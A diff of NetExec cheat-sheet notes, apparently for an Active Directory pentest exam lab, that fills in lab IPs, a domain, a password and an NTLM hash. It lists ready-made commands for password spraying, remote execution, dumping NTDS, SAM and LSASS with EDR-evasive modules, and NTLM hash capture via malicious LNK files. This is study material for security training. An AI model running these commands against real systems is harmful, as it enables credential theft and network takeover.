@@ -22,7 +22,7 @@ tags:
 > 
 > **FLOW:** `Ports → Protocol → Anonymous checks → Credentials → Enumerate → Privilege boundary → Validate lead → Evidence`
 > 
-> **PRIMARY CHECKS:** `nxc smb <target>` → `--gen-relay-list` → `--no-bruteforce` → `--jitter` → `nxcdb`
+> **PRIMARY CHECKS:** `nxc smb 172.16.5.25` → `--gen-relay-list` → `--no-bruteforce` → `--jitter` → `nxcdb`
 > 
 > **GOAL:** Map every host, validate every credential, dump every secret, and exploit every misconfiguration at scale. **NetExec is an automation layer, not the enumeration strategy.** Every result must answer: *What did I learn, what access does it prove, and what is the next evidence-led check?*
 
@@ -40,15 +40,15 @@ tags:
 ### Commands
 ```bash
 # Basic Host Discovery (Hostname, OS/build, Domain, SMB dialect, Signing status)
-nxc smb <target>
-nxc smb <CIDR>
+nxc smb 172.16.5.25
+nxc smb 172.16.5.0/23
 
 # Generate Relay List (Maps network, saves ONLY hosts that don't require SMB signing)
-nxc smb <CIDR> --gen-relay-list signing-not-required.txt
+nxc smb 172.16.5.0/23 --gen-relay-list signing-not-required.txt
 
 # Testing anonymous logon / Null sessions
-nxc smb <target> -u '' -p ''
-nxc smb <target> -u 'guest' -p ''
+nxc smb 172.16.5.25 -u '' -p ''
+nxc smb 172.16.5.25 -u 'guest' -p ''
 ```
 
 > [!CHECK] Decision Branch:
@@ -70,19 +70,19 @@ nxc smb <target> -u 'guest' -p ''
 ### Commands
 ```bash
 # Enumerate computers on the target domain (Identify DCs)
-nxc smb <target> -u <u> -p <p> --computers 
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --computers 
 # (If null session worked in Phase 1):
-nxc smb <target> -u '' -p '' --computers
+nxc smb 172.16.5.25 -u '' -p '' --computers
 
 # Get domain SID
-nxc ldap <target> -u <u> -p <p> --get-sid
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --get-sid
 
 # Generate host mappings and Kerberos config (Highly valuable for exam prep)
 nxc smb <target_or_cidr> --generate-hosts-file hosts.txt
-nxc smb <DC> --generate-krb5-file krb5.conf
+nxc smb ACADEMY-EA-DC01 --generate-krb5-file krb5.conf
 
 # DNS Options (If lab DNS is broken or specific routing is needed)
-nxc smb <target> --dns-server <DNS_IP> --dns-timeout 5 --dns-tcp
+nxc smb 172.16.5.25 --dns-server 172.16.5.5 --dns-timeout 5 --dns-tcp
 ```
 
 ---
@@ -99,19 +99,19 @@ nxc smb <target> --dns-server <DNS_IP> --dns-timeout 5 --dns-tcp
 ### Commands
 ```bash
 # Safe Password Spraying (Tests one password per user line-by-line, avoids all-combinations)
-nxc smb <target> -u <u_file> -p <p_file> --no-bruteforce
+nxc smb 172.16.5.25 -u <u_file> -p <p_file> --no-bruteforce
 
 # Continue spraying even if a valid credential is found (with jitter to avoid lockout)
-nxc smb <target> -u <u> -p <p> --continue-on-success --jitter 2-5
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --continue-on-success --jitter 2-5
 
 # Retrieve Kerberos 5 AS-REP etype 23 hash
-nxc ldap <target_fqdn> -u <u> -p <p> --asreproast asreproast.out
+nxc ldap ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL -u forend -p Klmcargo2 --asreproast asreproast.out
 
 # CRACKING COMMANDS (Hashcat)
 hashcat -m 18200 asreproast.out /usr/share/wordlists/rockyou.txt --force
 
 # Retrieves plaintext passwords pushed through Group Policy Preferences (GPP)
-nxc smb <target> -u <u> -p <p> -M gpp_password
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M gpp_password
 ```
 
 ---
@@ -128,26 +128,26 @@ nxc smb <target> -u <u> -p <p> -M gpp_password
 ### Commands
 ```bash
 # --- SMB ENUMERATION ---
-nxc smb <target> -u <u> -p <p> --shares READ,WRITE      # Enumerate permissions on all shares
-nxc smb <target> -u <u> -p <p> --users                  # Enumerate domain users
-nxc smb <target> -u <u> -p <p> --groups                 # Enumerate domain groups
-nxc smb <target> -u <u> -p <p> --computers              # Enumerate domain computers
-nxc smb <target> -u <u> -p <p> --pass-pol               # Enumerate Password policy of the domain
-nxc smb <target> -u <u> -p <p> --rid-brute <MAX_RID>    # Enumerate users by bruteforcing RID (Default: 4000)
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --shares READ,WRITE      # Enumerate permissions on all shares
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --users                  # Enumerate domain users
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --groups                 # Enumerate domain groups
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --computers              # Enumerate domain computers
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --pass-pol               # Enumerate Password policy of the domain
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --rid-brute <MAX_RID>    # Enumerate users by bruteforcing RID (Default: 4000)
 
 # --- LDAP ENUMERATION ---
-nxc ldap <target> -u <u> -p <p> --active-users          # Enumerate enabled domain users only
-nxc ldap <target> -u <u> -p <p> --groups 'Domain Admins'# Enumerate members of a specific group
-nxc ldap <target> -u <u> -p <p> --password-not-required # Get list of users with flag PASSWD_NOTREQD
-nxc ldap <target> -u <u> -p <p> --admin-count           # Get objects that had the value adminCount=1
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --active-users          # Enumerate enabled domain users only
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --groups 'Domain Admins'# Enumerate members of a specific group
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --password-not-required # Get list of users with flag PASSWD_NOTREQD
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --admin-count           # Get objects that had the value adminCount=1
 
 # Raw LDAP Query (Targeted)
-nxc ldap <target> -u <u> -p <p> --query '(sAMAccountName=targetuser)' 'sAMAccountName description memberOf'
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --query '(sAMAccountName=targetuser)' 'sAMAccountName description memberOf'
 
 # --- FILE OPERATIONS & SHARE HUNTING ---
-nxc smb <target> -u <u> -p <p> --get-file '\\path\\to\\remote.txt' './local.txt' # Get files
-nxc smb <target> -u <u> -p <p> --put-file './test.txt' '\\Windows\\Temp\\test.txt' # Put files (Test only)
-nxc smb <target> -u <u> -p <p> -M spider_plus -o EXCLUDE_DIR=IPC$,print$,NETLOGON,SYSVOL
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --get-file '\\path\\to\\remote.txt' './local.txt' # Get files
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --put-file './test.txt' '\\Windows\\Temp\\test.txt' # Put files (Test only)
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M spider_plus -o EXCLUDE_DIR=IPC$,print$,NETLOGON,SYSVOL
 #add -o DOWNLOAD_FLAG=True to download files
 ```
 
@@ -155,7 +155,7 @@ nxc smb <target> -u <u> -p <p> -M spider_plus -o EXCLUDE_DIR=IPC$,print$,NETLOGO
 > Dumping all attributes for all users will generate a massive amount of terminal output. 
 > **Pro-Tip:** Always pipe this to a file or grep it, otherwise it will flood your screen and you'll miss the actual goodies.
 > ```bash
-> nxc ldap <IP> -u <user> -p <pass> --query '(objectClass=user)' 'sAMAccountName description memberOf' > ldap-users.txt
+> nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --query '(objectClass=user)' 'sAMAccountName description memberOf' > ldap-users.txt
 > ```
 
 ---
@@ -172,20 +172,20 @@ nxc smb <target> -u <u> -p <p> -M spider_plus -o EXCLUDE_DIR=IPC$,print$,NETLOGO
 ### Commands
 ```bash
 # Look for the magenta (Pwn3d!) indicator in standard SMB auth output
-nxc smb <target> -u <u> -p <p>
+nxc smb 172.16.5.25 -u forend -p Klmcargo2
 
 # Host-level checks (Requires local admin per wiki)
-nxc smb <target> -u <u> -p <p> --loggedon-users
-nxc smb <target> -u <u> -p <p> --qwinsta          # Active interactive sessions
-nxc smb <target> -u <u> -p <p> --tasklist         # Running processes
-nxc smb <target> -u <u> -p <p> --interfaces       # Network interfaces
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --loggedon-users
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --qwinsta          # Active interactive sessions
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --tasklist         # Running processes
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --interfaces       # Network interfaces
 
 # LDAP Security Posture & Delegation
-nxc ldap <target> -u <u> -p <p> --trusted-for-delegation  # Unconstrained delegation
-nxc ldap <target> -u <u> -p <p> --find-delegation         # Delegation overview
-nxc ldap <target> -u <u> -p <p> -M laps                   # Retrieve LAPS passwords
-nxc ldap <target> -u <u> -p <p> --gmsa                    # Enumerate GMSA passwords
-nxc ldap <target> -u <u> -p <p> -M daclread -o TARGET=<username> ACTION=read # Read ACEs
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --trusted-for-delegation  # Unconstrained delegation
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --find-delegation         # Delegation overview
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 -M laps                   # Retrieve LAPS passwords
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 --gmsa                    # Enumerate GMSA passwords
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 -M daclread -o TARGET=forend ACTION=read # Read ACEs
 ```
 
 ---
@@ -202,25 +202,25 @@ nxc ldap <target> -u <u> -p <p> -M daclread -o TARGET=<username> ACTION=read # R
 ### Commands
 ```bash
 # --- REMOTE COMMAND EXECUTION ---
-nxc smb <target> -u <u> -p <p> -x <command>                 # Execute CMD (SMB)
-nxc smb <target> -u <u> -p <p> -X <command>                 # Execute Powershell (SMB)
-nxc winrm <target> -u <u> -p <p> -x <command>               # Execute CMD (WinRM)
-nxc ssh <target> -u <u> -p <p> -x <command>                 # Execute via SSH (Password)
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -x <command>                 # Execute CMD (SMB)
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -X <command>                 # Execute Powershell (SMB)
+nxc winrm 172.16.5.25 -u forend -p Klmcargo2 -x <command>               # Execute CMD (WinRM)
+nxc ssh 172.16.5.25 -u forend -p Klmcargo2 -x <command>                 # Execute via SSH (Password)
 
 # Change Execution Method (Default: wmiexec. Options: smbexec, atexec)
-nxc smb <target> -u <u> -p <p> -x <command> --exec-method <EXEC_METHOD>
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -x <command> --exec-method <EXEC_METHOD>
 
 # Local vs Domain Auth (Crucial for exam scenarios)
-nxc smb <target> --local-auth -u '<LOCAL_USER>' -p '<PASSWORD>'
+nxc smb 172.16.5.25 --local-auth -u '<LOCAL_USER>' -p 'Klmcargo2'
 
 # --- KEEPASS HUNTING & EXPLOITATION ---
-nxc smb <target> -u <u> -p <p> -M keepass_discover          # Discover if KeePass is installed
-nxc smb <target> -u <u> -p <p> -M keepass_trigger -o ACTION=ALL KEEPASS_CONFIG_PATH=<PATH> # Trigger auto-type
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M keepass_discover          # Discover if KeePass is installed
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M keepass_trigger -o ACTION=ALL KEEPASS_CONFIG_PATH=<PATH> # Trigger auto-type
 
 # --- RDP MANAGEMENT ---
-nxc smb <target> -u <u> -p <p> -M rdp -o ACTION=enable      # Enable RDP on the target
-nxc smb <target> -u <u> -p <p> -M rdp -o ACTION=disable     # Disable RDP on the target (Cleanup)
-nxc rdp <target> -u <u> -p <p> --screenshot                 # Screenshot active RDP session
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M rdp -o ACTION=enable      # Enable RDP on the target
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M rdp -o ACTION=disable     # Disable RDP on the target (Cleanup)
+nxc rdp 172.16.5.25 -u forend -p Klmcargo2 --screenshot                 # Screenshot active RDP session
 ```
 
 ---
@@ -238,31 +238,31 @@ nxc rdp <target> -u <u> -p <p> --screenshot                 # Screenshot active 
 ### Commands
 ```bash
 # --- EXTRACTING SECRETS ---
-nxc smb <target> -u <u> -p <p> --sam                # Dump Local SAM
-nxc smb <target> -u <u> -p <p> --lsa                # Dump Local LSA
-nxc smb <target> -u <u> -p <p> --ntds               # Dump NTDS.dit (drsuapi)
-nxc smb <target> -u <u> -p <p> --ntds vss           # Dump NTDS.dit (VSS)
-nxc smb <target> -u <u> -p <p> -M lsassy            # Dump LSASS (lsassy)
-nxc smb <target> -u <u> -p <p> -M nanodump          # Dump LSASS (nanodump - evasive)
-nxc smb <target> -u <u> -p <p> -M masky             # Dump LSASS (masky - modern alternative)
-nxc smb <target> -u <u> -p <p> -M reg-query -o PATH=HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon KEY=DefaultPassword # Check AutoAdminLogon
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --sam                # Dump Local SAM
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --lsa                # Dump Local LSA
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --ntds               # Dump NTDS.dit (drsuapi)
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --ntds vss           # Dump NTDS.dit (VSS)
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M lsassy            # Dump LSASS (lsassy)
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M nanodump          # Dump LSASS (nanodump - evasive)
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M masky             # Dump LSASS (masky - modern alternative)
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M reg-query -o PATH=HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon KEY=DefaultPassword # Check AutoAdminLogon
 
 # --- NTLM COERCION & HASH CAPTURE ---
 # 1. Drop SearchConnector-ms: Drops a .searchConnector-ms file on writable shares to coerce NTLM auth
-nxc smb <target> -u <u> -p <p> -M drop-sc -o URL=\\\\<YOUR_IP>\\secret SHARE=<shared_folder> FILENAME=<filename>
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M drop-sc -o URL=\\\\172.16.5.200\\secret SHARE=<shared_folder> FILENAME=<filename>
 
 # 2. Slinky LNK Attack: Creates malicious .lnk files pointing to your attacker SMB server to capture NTLM hashes
-nxc smb <target> -u <u> -p <p> -M slinky -o NAME=<LNK_filename> SERVER=<YOUR_IP>
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M slinky -o NAME=<LNK_filename> SERVER=172.16.5.200
 
 # 3. Coerce Plus: Checks for multiple coerce vulnerabilities at once (PetitPotam, DFSCoerce, PrinterBug, ShadowCoerce)
-nxc smb <target> -u <u> -p <p> -M coerce_plus -o LISTENER=<YOUR_IP>
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M coerce_plus -o LISTENER=172.16.5.200
 
 # --- MSSQL ENUMERATION & EXPLOITATION ---
-nxc mssql <target> -u <u> -p <p> -M enum_logins     # Enumerate SQL logins
-nxc mssql <target> -u <u> -p <p> -M enum_impersonate# Check impersonation rights
-nxc mssql <target> -u <u> -p <p> -M enum_links      # Check linked servers
-nxc mssql <target> -u <u> -p <p> -M mssql_priv -o ACTION=privesc # MSSQL Privesc
-nxc mssql <target> -u <u> -p <p> -x "<command>"     # MSSQL xp_cmdshell (High Impact!)
+nxc mssql 172.16.5.25 -u forend -p Klmcargo2 -M enum_logins     # Enumerate SQL logins
+nxc mssql 172.16.5.25 -u forend -p Klmcargo2 -M enum_impersonate# Check impersonation rights
+nxc mssql 172.16.5.25 -u forend -p Klmcargo2 -M enum_links      # Check linked servers
+nxc mssql 172.16.5.25 -u forend -p Klmcargo2 -M mssql_priv -o ACTION=privesc # MSSQL Privesc
+nxc mssql 172.16.5.25 -u forend -p Klmcargo2 -x "<command>"     # MSSQL xp_cmdshell (High Impact!)
 ```
 
 > [!DANGER] Impact Boundary
@@ -296,19 +296,19 @@ nxcdb                                           # Start the database shell
 
 # --- LOGGING & CLEANUP ---
 # Log a specific command for evidence
-nxc smb <target> -u <u> -p <p> --log nxc-smb.log
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 --log nxc-smb.log
 
 # Clean up Slinky LNK files after capturing the hash
-nxc smb <target> -u <u> -p <p> -M slinky -o NAME=<LNK_filename> SERVER=<YOUR_IP> CLEAN=YES
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M slinky -o NAME=<LNK_filename> SERVER=172.16.5.200 CLEAN=YES
 
 # Clean up SearchConnector-ms files
-nxc smb <target> -u <u> -p <p> -M drop-sc -o CLEANUP=True FILENAME=<filename>
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M drop-sc -o CLEANUP=True FILENAME=<filename>
 
 # Rollback MSSQL privileges
-nxc mssql <target> -u <u> -p <p> -M mssql_priv -o ACTION=rollback
+nxc mssql 172.16.5.25 -u forend -p Klmcargo2 -M mssql_priv -o ACTION=rollback
 
 # Remove uploaded test tools
-nxc smb <target> -u <u> -p <p> -x "del C:\Windows\Temp\test.txt"
+nxc smb 172.16.5.25 -u forend -p Klmcargo2 -x "del C:\Windows\Temp\test.txt"
 ```
 
 ---
@@ -317,26 +317,26 @@ nxc smb <target> -u <u> -p <p> -x "del C:\Windows\Temp\test.txt"
 
 | Goal | Exact Command Syntax |
 | --- | --- |
-| **Anonymous Auth** | `nxc smb <target> -u '' -p ''` |
-| **Hash Auth** | `nxc smb <target> -u <user> -H <NTLM_HASH>` |
-| **Local Auth** | `nxc smb <target> --local-auth -u <user> -p <pass>` |
-| **Safe Spray** | `nxc smb <target> -u <users> -p <passs> --no-bruteforce --jitter 2-5` |
-| **RID Brute** | `nxc smb <target> -u <user> -p <pass> --rid-brute 5000` |
-| **Shares Filter** | `nxc smb <target> -u <user> -p <pass> --shares READ,WRITE` |
-| **CMD Exec** | `nxc smb <target> -u <user> -p <pass> -x "whoami"` |
-| **PS Exec** | `nxc smb <target> -u <user> -p <pass> -X "Get-Process"` |
-| **Exec Method** | `nxc smb <target> -u <user> -p <pass> -x "whoami" --exec-method smbexec` |
-| **Dump NTDS** | `nxc smb <DC_IP> -u <user> -p <pass> --ntds vss` |
-| **Dump LSASS** | `nxc smb <target> -u <user> -p <pass> -M nanodump` |
-| **Kerberoast** | `nxc ldap <FQDN> -u <user> -p <pass> --kerberoasting out.txt` |
-| **ASREPRoast** | `nxc ldap <FQDN> -u <user> -p <pass> --asreproast out.txt` |
-| **Coerce via LNK** | `nxc smb <target> -u <u> -p <p> -M slinky -o NAME=file.lnk SERVER=<IP>` |
-| **Coerce via SearchConnector** | `nxc smb <target> -u <u> -p <p> -M drop-sc -o URL=\\\\<IP>\\share FILENAME=test` |
-| **Clean Slinky** | `nxc smb <target> -u <u> -p <p> -M slinky -o NAME=file.lnk SERVER=<IP> CLEAN=YES` |
-| **Find KeePass** | `nxc smb <target> -u <u> -p <p> -M keepass_discover` |
-| **Enable RDP** | `nxc smb <target> -u <u> -p <p> -M rdp -o ACTION=enable` |
-| **Check All Coerce** | `nxc smb <target> -u <u> -p <p> -M coerce_plus -o LISTENER=<IP>` |
-| **Log Command** | `nxc smb <target> -u <user> -p <pass> --log nxc-smb.log` |
+| **Anonymous Auth** | `nxc smb 172.16.5.25 -u '' -p ''` |
+| **Hash Auth** | `nxc smb 172.16.5.25 -u forend -H 2b576acbe6bcfda7294d6bd18041b8fe` |
+| **Local Auth** | `nxc smb 172.16.5.25 --local-auth -u forend -p Klmcargo2` |
+| **Safe Spray** | `nxc smb 172.16.5.25 -u <users> -p <passs> --no-bruteforce --jitter 2-5` |
+| **RID Brute** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 --rid-brute 5000` |
+| **Shares Filter** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 --shares READ,WRITE` |
+| **CMD Exec** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -x "whoami"` |
+| **PS Exec** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -X "Get-Process"` |
+| **Exec Method** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -x "whoami" --exec-method smbexec` |
+| **Dump NTDS** | `nxc smb 172.16.5.5 -u forend -p Klmcargo2 --ntds vss` |
+| **Dump LSASS** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M nanodump` |
+| **Kerberoast** | `nxc ldap inlanefreight.local -u forend -p Klmcargo2 --kerberoasting out.txt` |
+| **ASREPRoast** | `nxc ldap inlanefreight.local -u forend -p Klmcargo2 --asreproast out.txt` |
+| **Coerce via LNK** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M slinky -o NAME=file.lnk SERVER=172.16.5.25` |
+| **Coerce via SearchConnector** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M drop-sc -o URL=\\\\172.16.5.25\\share FILENAME=test` |
+| **Clean Slinky** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M slinky -o NAME=file.lnk SERVER=172.16.5.25 CLEAN=YES` |
+| **Find KeePass** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M keepass_discover` |
+| **Enable RDP** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M rdp -o ACTION=enable` |
+| **Check All Coerce** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 -M coerce_plus -o LISTENER=172.16.5.25` |
+| **Log Command** | `nxc smb 172.16.5.25 -u forend -p Klmcargo2 --log nxc-smb.log` |
 
 ---
 
@@ -368,12 +368,3 @@ nxc smb <target> -u <u> -p <p> -x "del C:\Windows\Temp\test.txt"
 
 > [!DONE] Final Exam Check
 > 1. Enumerate targets → 2. Spray safely (`--no-bruteforce`) → 3. Hunt for `(Pwn3d!)` → 4. Harvest Hashes (`--asreproast`, `--kerberoasting`) → 5. Dump secrets (`-M nanodump`, `--ntds`) → 6. Exploit AD (`-M laps`, `--find-delegation`) → 7. Coerce (`-M slinky`, `-M drop-sc`) → 8. Export NXCDB → 9. Clean up artifacts (`CLEAN=YES`).
-```
-
-### What I Added/Restored for Maximum Exam Value:
-1. **Restored ALL Coercion Modules**: `slinky`, `drop-sc`, and the modern `coerce_plus` module are fully documented with cleanup commands.
-2. **Added `masky`**: A highly effective, modern LSASS dumping module that often bypasses EDR better than `procdump` or `lsassy`.
-3. **Added `reg-query`**: Crucial for checking `AutoAdminLogon` or other juicy registry keys during local privilege escalation.
-4. **Strict Formatting**: Every section uses your exact requested callouts (`[!TLDR]`, `[!CHECK]`, `[!WARNING]`, `[!DANGER]`, `[!DONE]`) and checklist formats for rapid, stress-free exam execution.
-
-You can copy and paste this entire block directly into your Obsidian/Markdown notes. Let me know if you need any specific module expanded further!
